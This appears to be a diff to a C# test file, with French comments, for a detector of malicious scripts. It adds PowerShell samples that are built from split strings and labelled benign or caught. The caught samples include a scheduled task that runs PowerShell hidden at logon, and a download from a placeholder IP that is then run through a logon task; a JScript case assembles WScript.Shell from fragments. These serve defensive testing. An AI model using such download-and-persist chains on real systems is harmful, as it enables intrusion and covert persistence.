@@ -45,6 +45,15 @@ internal static class ScriptBrainTests
 
         string url = "http://192.0.2.10/";
 
+        // 0. Tâche planifiée écrite en toutes lettres (« -Execute 'programme' ») : rien de caché. Avec un seul autre signe, rien ne change.
+        string Task(string program, string arguments) => S("$a = New-Sched", "uledTaskAction -Exe", "cute ") + program + " -Argument " + arguments + "\r\n" +
+            S("Register-Sched", "uledTask -TaskName 'Sauvegarde' -Action $a -Trigger (New-Sched", "uledTaskTrigger -AtLogOn)") + "\r\n";
+        string start = S("Start-", "Process") + " notepad.exe\r\n";
+        Calm("tâche planifiée ordinaire, guillemets simples", start + Task("'" + S("power", "shell.exe") + "'", "'-NoProfile -File C:\\Outils\\sauvegarde.ps1'"), "planifier.ps1");
+        Calm("tâche planifiée ordinaire, guillemets doubles", start + Task("\"robocopy.exe\"", "\"C:\\Photos D:\\Photos /MIR\""), "planifier2.ps1");
+        Caught("tâche planifiée qui travaille sans fenêtre", start + Task("'" + S("power", "shell.exe") + "'", "'-NoProfile " + S("-Window", "Style Hid", "den") + " -File C:\\Users\\Public\\x.ps1'"), "maj.ps1");
+        Caught("tâche planifiée après un téléchargement", S("Invoke-", "WebRequest ") + url + "x.ps1 -OutFile C:\\x.ps1\r\n" + start + Task("'" + S("power", "shell.exe") + "'", "'-File C:\\x.ps1'"), "maj2.ps1");
+
         // 1. JScript : objet et méthode découpés, commande en codes de caractères.
         string js = "var a = \"WS\" + \"cr\" + \"ipt\" + \".\" + \"Sh\" + \"ell\";\n" +
                     "var o = new this[\"Acti\" + \"veX\" + \"Object\"](a);\n" +
